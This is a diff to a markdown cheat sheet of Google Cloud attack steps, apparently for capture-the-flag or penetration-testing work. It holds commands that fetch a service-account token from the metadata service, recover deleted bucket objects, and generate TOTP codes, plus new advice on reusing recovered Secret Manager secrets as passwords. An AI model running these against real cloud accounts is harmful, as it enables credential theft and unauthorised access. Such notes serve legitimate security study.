@@ -37,10 +37,13 @@ gsutil cp 'gs://<bucket>/<path>#<generation>' .
 gsutil iam get gs://<bucket>/
 ```
 
+Config files deleted from buckets (`firestore.json`, `.env`) are a common chain link.
+
 ## GCP Metadata service (IMDS)
 
 ```bash
 # From inside a GCP VM
+gcloud compute instances describe $(hostname)    # find attached SA
 # Service account token
 curl -H "Metadata-Flavor: Google" \
   http://metadata.google.internal/computeMetadata/v1/instance/service-accounts/default/token
@@ -124,6 +127,8 @@ oathtool -b <BASE32_SECRET> --totp
 
 python3 -c "import pyotp; print(pyotp.TOTP('<BASE32>').now())"
 ```
+
+Combine with password reuse — try every recovered Secret Manager version as a login password before attempting to crack the bcrypt hash.
 
 ## Cloud Functions
 
